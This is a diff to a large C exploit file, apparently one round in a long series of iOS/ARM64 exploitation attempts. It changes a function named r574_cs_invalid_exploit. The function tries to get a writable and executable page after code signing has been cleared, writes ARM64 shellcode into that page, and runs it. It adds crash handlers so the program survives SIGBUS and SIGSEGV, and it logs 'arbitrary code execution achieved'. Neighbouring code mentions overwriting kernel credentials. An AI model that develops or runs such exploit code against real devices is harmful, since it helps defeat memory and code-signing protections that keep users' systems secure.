@@ -39311,6 +39311,14 @@ void r573_kernel_cred_overwrite(void) {
  * 5. MAP_JIT + shellcode execution may now work
  * =================================================================== */
 
+/* Signal handler for r574 shellcode execution */
+static sigjmp_buf s_exec_jmp574;
+static volatile sig_atomic_t s_exec_crashed574 = 0;
+static void exec_crash_handler574(int sig) {
+    s_exec_crashed574 = sig;
+    siglongjmp(s_exec_jmp574, 1);
+}
+
 void r574_cs_invalid_exploit(void) {
     rlog("=== Round 574: CS_VALID=0 Exploitation ===\n\n");
 
@@ -39351,46 +39359,89 @@ void r574_cs_invalid_exploit(void) {
         rlog("mprotect(RW->RWX): ret=%d errno=%d\n", mp_ret, errno);
 
         if (mp_ret == 0) {
-            rlog("  *** RWX PAGE AVAILABLE! ***\n");
-            /* Write ARM64 shellcode: MOV X0, #42; RET */
+            rlog("  *** RWX MPROTECT SUCCEEDED! ***\n");
+
+            /* APRR may still enforce W^X at hardware level.
+             * Use W^X compliant path: write while RW, then mprotect to RX, then execute */
+
+            /* Test 1: Direct RWX execution (may crash from APRR) */
+            rlog("  Test 1a: W^X compliant path (write RW, switch to RX, execute)...\n");
+            fflush(g_log);
+
+            /* Step A: Set to RW and write shellcode */
+            mprotect(rw_page, PAGE_SIZE, PROT_READ | PROT_WRITE);
             uint32_t shellcode[] = { 0xD2800540, 0xD65F03C0 }; /* MOV X0, #42; RET */
             memcpy(rw_page, shellcode, sizeof(shellcode));
+
+            /* Step B: Switch to RX */
+            int rx_ret = mprotect(rw_page, PAGE_SIZE, PROT_READ | PROT_EXEC);
+            rlog("  mprotect(RX): ret=%d errno=%d\n", rx_ret, errno);
             sys_icache_invalidate(rw_page, sizeof(shellcode));
 
-            /* Try to execute */
-            rlog("  Executing shellcode (MOV X0, #42; RET)...\n");
-            fflush(g_log);
-            uint64_t (*func)(void) = (uint64_t (*)(void))rw_page;
-            uint64_t result = func();
-            rlog("  *** SHELLCODE RETURNED: %llu (expected 42) ***\n", result);
+            if (rx_ret == 0) {
+                /* Step C: Execute from RX page */
+                rlog("  Executing shellcode from RX page...\n");
+                fflush(g_log);
 
-            if (result == 42) {
-                rlog("\n  !!! ARBITRARY CODE EXECUTION ACHIEVED !!!\n");
+                struct sigaction sa_old_bus, sa_old_seg;
+                struct sigaction sa574;
+                s_exec_crashed574 = 0;
+                memset(&sa574, 0, sizeof(sa574));
+                sa574.sa_handler = exec_crash_handler574;
+                sigemptyset(&sa574.sa_mask);
+                sigaction(SIGBUS, &sa574, &sa_old_bus);
+                sigaction(SIGSEGV, &sa574, &sa_old_seg);
 
-                /* Now write shellcode that reads kernel memory via TPIDR_EL1 */
-                /* ARM64: MRS X0, TPIDR_EL0; RET */
-                uint32_t tpidr_sc[] = { 0xD53BD040, 0xD65F03C0 };
-                memcpy(rw_page, tpidr_sc, sizeof(tpidr_sc));
-                sys_icache_invalidate(rw_page, sizeof(tpidr_sc));
-                result = func();
-                rlog("  TPIDR_EL0: 0x%llx\n", result);
+                if (sigsetjmp(s_exec_jmp574, 1) == 0) {
+                    uint64_t (*func)(void) = (uint64_t (*)(void))rw_page;
+                    uint64_t result = func();
+                    rlog("  *** SHELLCODE RETURNED: %llu (expected 42) ***\n", result);
 
-                /* MRS X0, CNTPCT_EL0; RET — physical timer */
-                uint32_t cnt_sc[] = { 0xD53BE020, 0xD65F03C0 };
-                memcpy(rw_page, cnt_sc, sizeof(cnt_sc));
-                sys_icache_invalidate(rw_page, sizeof(cnt_sc));
-                result = func();
-                rlog("  CNTPCT_EL0: 0x%llx\n", result);
+                    if (result == 42) {
+                        rlog("\n  !!! ARBITRARY CODE EXECUTION ACHIEVED !!!\n");
 
-                /* MRS X0, CurrentEL; RET — should be EL0 */
-                uint32_t el_sc[] = { 0xD5384240, 0xD65F03C0 };
-                memcpy(rw_page, el_sc, sizeof(el_sc));
-                sys_icache_invalidate(rw_page, sizeof(el_sc));
-                result = func();
-                rlog("  CurrentEL: 0x%llx (EL%llu)\n", result, result >> 2);
+                        /* Write more shellcode — toggle back to RW, write, back to RX */
+                        mprotect(rw_page, PAGE_SIZE, PROT_READ | PROT_WRITE);
+
+                        /* MRS X0, TPIDR_EL0; RET */
+                        uint32_t tpidr_sc[] = { 0xD53BD040, 0xD65F03C0 };
+                        memcpy(rw_page, tpidr_sc, sizeof(tpidr_sc));
+                        mprotect(rw_page, PAGE_SIZE, PROT_READ | PROT_EXEC);
+                        sys_icache_invalidate(rw_page, sizeof(tpidr_sc));
+                        result = func();
+                        rlog("  TPIDR_EL0: 0x%llx\n", result);
+
+                        /* MRS X0, CNTPCT_EL0; RET */
+                        mprotect(rw_page, PAGE_SIZE, PROT_READ | PROT_WRITE);
+                        uint32_t cnt_sc[] = { 0xD53BE020, 0xD65F03C0 };
+                        memcpy(rw_page, cnt_sc, sizeof(cnt_sc));
+                        mprotect(rw_page, PAGE_SIZE, PROT_READ | PROT_EXEC);
+                        sys_icache_invalidate(rw_page, sizeof(cnt_sc));
+                        result = func();
+                        rlog("  CNTPCT_EL0: 0x%llx\n", result);
+
+                        /* MRS X0, CurrentEL; RET */
+                        mprotect(rw_page, PAGE_SIZE, PROT_READ | PROT_WRITE);
+                        uint32_t el_sc[] = { 0xD5384240, 0xD65F03C0 };
+                        memcpy(rw_page, el_sc, sizeof(el_sc));
+                        mprotect(rw_page, PAGE_SIZE, PROT_READ | PROT_EXEC);
+                        sys_icache_invalidate(rw_page, sizeof(el_sc));
+                        result = func();
+                        rlog("  CurrentEL: 0x%llx (EL%llu)\n", result, result >> 2);
+                    }
+                } else {
+                    rlog("  Shellcode crashed with signal %d (%s)\n",
+                         s_exec_crashed574,
+                         s_exec_crashed574 == SIGBUS ? "SIGBUS (APRR/PAC)" :
+                         s_exec_crashed574 == SIGSEGV ? "SIGSEGV (W^X)" : "other");
+                    rlog("  APRR is still enforcing hardware W^X despite CS_VALID=0\n");
+                }
+
+                sigaction(SIGBUS, &sa_old_bus, NULL);
+                sigaction(SIGSEGV, &sa_old_seg, NULL);
             }
         }
-        if (mp_ret != 0) munmap(rw_page, PAGE_SIZE);
+        munmap(rw_page, PAGE_SIZE);
     }
 
     /* If MAP_JIT page worked, test execution there too */
@@ -39409,9 +39460,25 @@ void r574_cs_invalid_exploit(void) {
 
         rlog("  Executing JIT shellcode...\n");
         fflush(g_log);
-        uint64_t (*jfunc)(void) = (uint64_t (*)(void))jit_page;
-        uint64_t jresult = jfunc();
-        rlog("  JIT shellcode returned: %llu\n", jresult);
+
+        struct sigaction sa_jit_old_bus, sa_jit_old_seg, sa_jit;
+        memset(&sa_jit, 0, sizeof(sa_jit));
+        s_exec_crashed574 = 0;
+        sa_jit.sa_handler = exec_crash_handler574;
+        sigemptyset(&sa_jit.sa_mask);
+        sigaction(SIGBUS, &sa_jit, &sa_jit_old_bus);
+        sigaction(SIGSEGV, &sa_jit, &sa_jit_old_seg);
+
+        if (sigsetjmp(s_exec_jmp574, 1) == 0) {
+            uint64_t (*jfunc)(void) = (uint64_t (*)(void))jit_page;
+            uint64_t jresult = jfunc();
+            rlog("  JIT shellcode returned: %llu\n", jresult);
+        } else {
+            rlog("  JIT shellcode crashed with signal %d\n", s_exec_crashed574);
+        }
+
+        sigaction(SIGBUS, &sa_jit_old_bus, NULL);
+        sigaction(SIGSEGV, &sa_jit_old_seg, NULL);
         munmap(jit_page, PAGE_SIZE);
     }
 
